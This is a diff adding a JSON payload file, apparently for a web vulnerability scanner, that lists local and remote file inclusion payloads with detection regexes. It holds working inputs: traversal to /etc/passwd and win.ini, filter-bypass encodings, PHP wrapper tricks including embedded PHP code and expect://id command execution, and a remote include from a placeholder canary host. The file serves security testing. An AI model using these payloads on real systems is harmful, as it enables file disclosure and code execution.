@@ -1,0 +1,389 @@
+{
+  "schema_version": 2,
+  "category": "lfi",
+  "name": "Local & Remote File Inclusion",
+  "payloads": [
+    {
+      "id": "lfi_etc_passwd_relative",
+      "payload": "../../../../../../../../etc/passwd",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "baseline",
+        "traversal"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:[^:]*:0:0:"
+      },
+      "name": "Relative traversal to /etc/passwd"
+    },
+    {
+      "id": "lfi_etc_passwd_dotdot_double",
+      "payload": "....//....//....//....//etc/passwd",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "waf-bypass",
+        "traversal"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:[^:]*:0:0:"
+      },
+      "name": "Traversal with ....// (single-strip filter bypass)",
+      "bypass_techniques": [
+        "nested_dotdot"
+      ]
+    },
+    {
+      "id": "lfi_etc_passwd_absolute",
+      "payload": "/etc/passwd",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "baseline",
+        "absolute"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:[^:]*:0:0:"
+      },
+      "name": "Absolute path"
+    },
+    {
+      "id": "lfi_proc_self_environ",
+      "payload": "/proc/self/environ",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "linux",
+        "environment"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "PATH=|HOME=|PWD="
+      },
+      "name": "Linux process environment"
+    },
+    {
+      "id": "lfi_proc_version",
+      "payload": "/proc/version",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "medium",
+      "tags": [
+        "linux",
+        "fingerprint"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "Linux version \\d+"
+      },
+      "name": "Kernel version disclosure"
+    },
+    {
+      "id": "lfi_win_ini_backslash",
+      "payload": "..\\..\\..\\..\\..\\..\\windows\\win.ini",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "windows",
+        "traversal"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "\\[fonts\\]|\\[extensions\\]"
+      },
+      "name": "Windows traversal (backslashes)"
+    },
+    {
+      "id": "lfi_win_ini_drive",
+      "payload": "C:\\Windows\\win.ini",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "windows",
+        "absolute"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "\\[fonts\\]|\\[extensions\\]"
+      },
+      "name": "Windows absolute path"
+    },
+    {
+      "id": "lfi_null_byte",
+      "payload": "../../../../../../../../etc/passwd%00",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "legacy",
+        "null-byte"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:[^:]*:0:0:"
+      },
+      "name": "Null byte truncation (PHP < 5.3.4)",
+      "bypass_techniques": [
+        "null_byte"
+      ]
+    },
+    {
+      "id": "lfi_php_filter_base64",
+      "payload": "php://filter/convert.base64-encode/resource=index.php",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "php",
+        "wrapper",
+        "source-disclosure"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "[A-Za-z0-9+/]{60,}={0,2}"
+      },
+      "name": "PHP base64 filter wrapper (source disclosure)",
+      "description": "Proof: the response body is a long base64 blob, not HTML."
+    },
+    {
+      "id": "lfi_php_filter_convert_iconv",
+      "payload": "php://filter/convert.iconv.UTF-8.UTF-16/resource=index.php",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "php",
+        "wrapper",
+        "waf-bypass"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "<\\?php|\\x00p\\x00h\\x00p"
+      },
+      "name": "PHP iconv filter (no base64 keyword)",
+      "bypass_techniques": [
+        "charset_conversion"
+      ]
+    },
+    {
+      "id": "lfi_php_filter_rot13",
+      "payload": "php://filter/read=string.rot13/resource=index.php",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "php",
+        "wrapper"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "<\\?cuc|cnffjbeq"
+      },
+      "name": "PHP rot13 filter",
+      "bypass_techniques": [
+        "rot13"
+      ]
+    },
+    {
+      "id": "lfi_php_data_wrapper",
+      "payload": "data://text/plain;base64,PD9waHAgZWNobyAic2VudGluZWwiOz8+",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "php",
+        "wrapper",
+        "rce-potential"
+      ],
+      "oracle": {
+        "type": "marker_reflection",
+        "markers": [
+          "sentinel"
+        ]
+      },
+      "name": "data:// wrapper (allow_url_include)",
+      "description": "Base64 body is <?php echo \"sentinel\";?>; the word appearing proves execution."
+    },
+    {
+      "id": "lfi_php_input_wrapper",
+      "payload": "php://input",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "php",
+        "wrapper"
+      ],
+      "oracle": {
+        "type": "manual"
+      },
+      "name": "php://input (POST body treated as file)",
+      "description": "Send the payload as the POST body as well; it only resolves under allow_url_include."
+    },
+    {
+      "id": "lfi_zip_wrapper",
+      "payload": "zip://uploads/avatar.png%23shell.php",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "php",
+        "wrapper",
+        "upload-chain"
+      ],
+      "oracle": {
+        "type": "manual"
+      },
+      "name": "zip:// wrapper over an uploaded archive"
+    },
+    {
+      "id": "lfi_phar_wrapper",
+      "payload": "phar://uploads/avatar.jpg/shell.php",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "php",
+        "wrapper",
+        "upload-chain"
+      ],
+      "oracle": {
+        "type": "manual"
+      },
+      "name": "phar:// wrapper (works on non-deserialising sinks)"
+    },
+    {
+      "id": "lfi_expect_wrapper",
+      "payload": "expect://id",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "php",
+        "wrapper",
+        "rce"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "uid=\\d+"
+      },
+      "name": "expect:// wrapper (direct RCE)"
+    },
+    {
+      "id": "lfi_rfi_https",
+      "payload": "https://CANARY/sentinel.txt",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "rfi",
+        "oob"
+      ],
+      "oracle": {
+        "type": "oob"
+      },
+      "name": "Remote file include over HTTPS",
+      "description": "The canary host logs a request only if the server fetched the file."
+    },
+    {
+      "id": "lfi_php_session_poison",
+      "payload": "/var/lib/php/sessions/sess_CANARY",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "medium",
+      "tags": [
+        "php",
+        "session-poison"
+      ],
+      "oracle": {
+        "type": "manual"
+      },
+      "name": "Session file inclusion (poison then include)"
+    },
+    {
+      "id": "lfi_double_url_traversal",
+      "payload": "%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "waf-bypass",
+        "encoding"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:[^:]*:0:0:"
+      },
+      "name": "Double-encoded traversal",
+      "bypass_techniques": [
+        "double_url_encoding"
+      ]
+    },
+    {
+      "id": "lfi_legacy_etc_passwd",
+      "payload": "../../../../../../../../../etc/passwd",
+      "contexts": [
+        "path",
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "traversal",
+        "legacy"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:[^:]*:0:0:"
+      },
+      "name": "Legacy deep traversal"
+    }
+  ]
+}
